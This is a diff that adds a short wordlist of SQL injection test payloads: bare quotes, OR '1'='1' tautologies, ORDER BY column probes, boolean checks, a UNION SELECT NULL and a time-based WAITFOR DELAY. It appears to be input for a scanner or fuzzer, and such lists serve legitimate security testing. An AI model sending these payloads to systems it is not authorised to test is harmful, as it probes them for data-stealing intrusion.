@@ -1,0 +1,12 @@
+'
+"
+' OR '1'='1
+" OR "1"="1
+' OR '1'='1'--
+" OR "1"="1"--
+1' ORDER BY 1--
+1' ORDER BY 10--
+1 AND 1=1
+1 AND 1=2
+' UNION SELECT NULL--
+'; WAITFOR DELAY '0:0:3'--
